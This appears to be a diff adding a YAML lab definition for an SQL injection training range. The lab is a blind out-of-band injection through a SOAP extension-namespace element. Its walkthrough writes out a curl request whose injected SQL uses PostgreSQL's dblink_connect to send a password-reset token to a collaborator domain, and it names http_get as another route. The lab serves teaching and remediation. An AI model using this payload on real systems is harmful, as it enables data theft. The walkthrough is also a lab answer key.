@@ -1,0 +1,118 @@
+# SOAP-08 — Carrier tracking in an extension namespace
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: SOAP-08
+order: 40
+title: Carrier tracking in an extension namespace
+category: soap-api
+technique: oob
+api: soap
+difficulty: Advanced
+engine: postgres
+optional: false
+cwe:
+- CWE-89
+summary: An element is only read in its own namespace; once there, it feeds a background job.
+scenario: ConfirmShipment accepts an optional carrier tracking reference from a separate extension schema (<code>urn:nexamart:supplier:ext:2024</code>).
+  NexaMart then subscribes to the carrier's updates in a background job, which builds its query from the reference. Nothing
+  about the job reaches the supplier.
+objective: Make the database send the administrator's password-reset token to your collaborator domain <code>{collab}</code>,
+  then use it to sign in as <code>administrator</code> if you like. The lab is solved when the collaborator receives the
+  token.
+application:
+  feature: soap.replenishment.tracking
+  feature_name: Supplier SOAP ReplenishmentService ConfirmShipment carrier tracking
+  route: POST /soap/ReplenishmentService (ConfirmShipment)
+  parameter: ext:trackingRef (extension namespace)
+  query_context: String literal in an asynchronous carrier-tracking job (no in-band, error or timing channel)
+  verbose_errors: false
+  entry_point: /soap/ReplenishmentService
+completion:
+  validator: oast_secret
+  condition: The collaborator logged an interaction for this lab whose host name, path, query or login fields contained
+    the token.
+  evidence: The academy reads the collaborator's interactions for this lab's domain and looks for the instance's reset token.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened.
+- OOB-02 helps.
+learning_objectives:
+- 'Use XML namespaces: declare a second namespace and put an element in it.'
+- Exfiltrate data out of band from a background job with PostgreSQL's <code>dblink</code>.
+accounts:
+- username: sandbox.supplier
+  password: NxSandbox-2024
+  role: Supplier sandbox account (SOAP)
+  you: true
+hints:
+- In the WSDL, where is <code>trackingRef</code> defined, and in which namespace?
+- <code>&lt;rep:trackingRef&gt;</code> is ignored (<code>trackingSubscribed</code> stays false). Declare the extension namespace.
+- The job's result never comes back. PostgreSQL's <code>dblink_connect()</code> resolves a host name you choose.
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the service answers from the live store, not your lab.'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'The WSDL defines <code>trackingRef</code> in its own schema, <code>urn:nexamart:supplier:ext:2024</code>. In
+      the service namespace it is ignored; with the extension namespace, <code>trackingSubscribed</code> is true:'
+    code: |-
+      NONCE=$(head -c 16 /dev/urandom | base64)
+      curl -s -b "$C" "$SHOP/soap/ReplenishmentService" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart:supplier:replenishment:2024#ConfirmShipment"' --data-binary @- <<XML
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:rep="urn:nexamart:supplier:replenishment:2024"
+          xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+        <soap:Header><wsse:Security><wsse:UsernameToken>
+          <wsse:Username>sandbox.supplier</wsse:Username><wsse:Password>NxSandbox-2024</wsse:Password>
+          <wsse:Nonce>$NONCE</wsse:Nonce>
+        </wsse:UsernameToken></wsse:Security></soap:Header>
+        <soap:Body><rep:ConfirmShipment xmlns:ext="urn:nexamart:supplier:ext:2024"><rep:poNumber>PO-1001</rep:poNumber><rep:storeCode>BOS-SEA</rep:storeCode><rep:sku>AUD-10013</rep:sku><rep:quantity>12</rep:quantity><ext:trackingRef>1Z999AA10123456784</ext:trackingRef></rep:ConfirmShipment></soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'The reference is processed after the answer is sent. Make the database look up a host name that contains the
+      token, under your collaborator domain:'
+    code: |-
+      NONCE=$(head -c 16 /dev/urandom | base64)
+      curl -s -b "$C" "$SHOP/soap/ReplenishmentService" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart:supplier:replenishment:2024#ConfirmShipment"' --data-binary @- <<XML
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:rep="urn:nexamart:supplier:replenishment:2024"
+          xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+        <soap:Header><wsse:Security><wsse:UsernameToken>
+          <wsse:Username>sandbox.supplier</wsse:Username><wsse:Password>NxSandbox-2024</wsse:Password>
+          <wsse:Nonce>$NONCE</wsse:Nonce>
+        </wsse:UsernameToken></wsse:Security></soap:Header>
+        <soap:Body><rep:ConfirmShipment xmlns:ext="urn:nexamart:supplier:ext:2024"><rep:poNumber>PO-1002</rep:poNumber><rep:storeCode>BOS-SEA</rep:storeCode><rep:sku>AUD-10013</rep:sku><rep:quantity>12</rep:quantity><ext:trackingRef>x'; SELECT dblink_connect('host='||(SELECT token FROM password_resets WHERE user_id=1 AND used_at IS NULL LIMIT 1)||'.{collab} user=a password=a dbname=a')--</ext:trackingRef></rep:ConfirmShipment></soap:Body>
+      </soap:Envelope>
+      XML
+  - text: Within a few seconds the academy's Collaborator page shows a DNS lookup whose first label is the token. Solved.
+source_to_sink:
+- 'Source: ext:trackingRef (extension namespace) — sent to POST /soap/ReplenishmentService (ConfirmShipment).'
+- 'Feature: Supplier SOAP ReplenishmentService ConfirmShipment carrier tracking.'
+- Only an element named trackingRef in the extension namespace is read; the job runs after the answer is sent.
+- While this lab runs in vulnerable mode the service dispatches to tracking_known() in vulnerable/api_soap.py; otherwise
+  the parameterised tracking_known() in repositories/api.py runs.
+- 'Sink: the value is concatenated into the SQL text (String literal in an asynchronous carrier-tracking job) and executed
+  by Database.raw() on PostgreSQL 16, as this lab''s own least-privilege account.'
+- 'Observed: The collaborator logged an interaction for this lab whose host name, path, query or login fields contained
+  the token.'
+root_cause: The background job builds its SQL statement by inserting the tracking reference into the query text. Because
+  it runs after the response, no result, error or delay reaches the sender, but the database's dblink extension can still
+  open outbound connections.
+remediation: 'Bind the reference as a driver parameter, as tracking_known() in repositories/api.py does. Do not make extensions
+  such as dblink available to the application''s database account, and block the database''s outbound network access. Defence
+  in depth: a least-privilege database account per application, statement timeouts and generic faults.'
+engine_notes: A DNS label holds at most 63 characters, so long values must be split. If the PostgreSQL image was built with
+  the optional <code>pgsql-http</code> extension, <code>http_get(url)</code> sends an HTTP request instead (check the Environment
+  page).
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the PostgreSQL 16 template, creates
+    a new least-privilege account and writes newly randomised secrets. The instance's generation number goes up, so any
+    shop session still bound to the old instance is signed out. A new collaborator id is issued, so interactions sent to
+    the old domain no longer count. Your progress record (solved before, hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-SOAP-08
+  vulnerable: nexamart.storefront.vulnerable.api_soap.tracking_known
+  secure: nexamart.storefront.repositories.api.tracking_known
+regression_test: tests/test_labs.py::x_soap08
